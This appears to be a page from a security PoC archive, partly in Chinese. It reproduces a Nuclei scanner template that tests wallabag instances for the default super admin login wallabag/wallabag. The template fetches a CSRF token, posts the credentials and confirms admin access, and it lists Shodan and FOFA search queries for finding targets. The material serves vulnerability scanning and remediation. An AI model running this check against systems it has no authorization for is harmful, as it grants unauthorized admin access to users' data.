@@ -1,0 +1,134 @@
+---
+title: 'wallabag-default-login: wallabag - Default Login'
+cve: ''
+severity: 高危
+type: ''
+product: ''
+published: '2026-11-29'
+poc: Public
+language: yaml
+source: https://github.com/projectdiscovery/nuclei-templates/blob/main/http/default-logins/wallabag/wallabag-default-login.yaml
+biupoc_url: https://poc.biu.life/ti/AowHBgxFQT4mYjbrPBTKjVFJDkKd07UuR88ZN6czsQzjiNKW5Hc-nlfH9ETJPG-KAOrnsCjLHND-VLXB
+references:
+- https://github.com/projectdiscovery/nuclei-templates/blob/main/http/default-logins/wallabag/wallabag-default-login.yaml
+---
+
+# wallabag-default-login: wallabag - Default Login
+
+> 数据来源：[BiuPoC](https://poc.biu.life/ti/AowHBgxFQT4mYjbrPBTKjVFJDkKd07UuR88ZN6czsQzjiNKW5Hc-nlfH9ETJPG-KAOrnsCjLHND-VLXB) ｜ 归档时间：2026-12-09
+> 仅用于安全研究与授权测试，请勿用于未授权访问。
+
+## 概要
+
+- **危害等级**：高危
+- **收录日期**：2026-11-29
+- **PoC 状态**：Public
+
+## 描述
+
+wallabag was found using default credentials. The official Docker image runs the wallabag:install command in non-interactive mode when it creates a new database, and this command adds the super admin account wallabag with the password wallabag. An attacker who logs in can read and change every saved article, create API clients, and manage users and the instance settings.
+
+## PoC
+
+```yaml
+id: wallabag-default-login
+
+info:
+  name: wallabag - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    wallabag was found using default credentials. The official Docker image runs the wallabag:install command in non-interactive mode when it creates a new database, and this command adds the super admin account wallabag with the password wallabag. An attacker who logs in can read and change every saved article, create API clients, and manage users and the instance settings.
+  impact: |
+    An attacker with default credentials gains super admin access to wallabag, allowing them to read all saved articles and annotations, create API client credentials and add or change user accounts.
+  remediation: |
+    Change the password of the wallabag account or create a new administrator account and remove the default one.
+  reference:
+    - https://github.com/wallabag/docker#how-to-use-this-image
+    - https://github.com/wallabag/docker/blob/master/root/entrypoint.sh
+    - https://github.com/wallabag/wallabag/blob/2.6.17/src/Wallabag/CoreBundle/Command/InstallCommand.php
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+    cpe: cpe:2.3:a:wallabag:wallabag:*:*:*:*:*:*:*:*
+  metadata:
+    verified: true
+    vendor: wallabag
+    product: wallabag
+    shodan-query: http.title:"wallabag"
+    fofa-query: title="wallabag"
+  tags: wallabag,default-login,vuln
+
+variables:
+  username: wallabag
+  password: wallabag
+
+flow: http(1) && http(2) && http(3)
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/login"
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains_all(body, "wallabag</title>", "/login_check\"", "name=\"_csrf_token\"")'
+        condition: and
+        internal: true
+
+    extractors:
+      - type: regex
+        name: csrf
+        part: body
+        group: 1
+        regex:
+          - 'name="_csrf_token" value="([^"]+)"'
+        internal: true
+
+  - method: POST
+    path:
+      - "{{BaseURL}}/login_check"
+
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+
+    body: "_username={{username}}&_password={{password}}&_csrf_token={{csrf}}"
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 302'
+          - 'contains(header, "PHPSESSID=")'
+          - 'regex("(?mi)^location:\\s*\\S", header)'
+          - '!regex("(?mi)^location:.*/login", header)'
+        condition: and
+        internal: true
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/config"
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(content_type, "text/html")'
+          - 'contains_all(body, "wallabag</title>", "/logout\"", "name=\"config[items_per_page]\"", "name=\"config[_token]\"")'
+        condition: and
+
+    extractors:
+      - type: dsl
+        dsl:
+          - username + ":" + password
+# digest: 4a0a0047304502210098474564ad6bd6c24358bbe4d329798d17646c26dd3ff2d60d3a4d76f43a99d702202885c91bec32b24459c9e00fe852d449924fb69c4b59b1ca13e0644990d0f57a:922c64590222798bb761d5b6d8e72950
+```
+
+独立文件：[`pocs/2026/2026_wallabag-default-login-wallabag-default-login.yaml`](../../pocs/2026/2026_wallabag-default-login-wallabag-default-login.yaml)
+
+
+## 参考链接
+
+- https://github.com/projectdiscovery/nuclei-templates/blob/main/http/default-logins/wallabag/wallabag-default-login.yaml
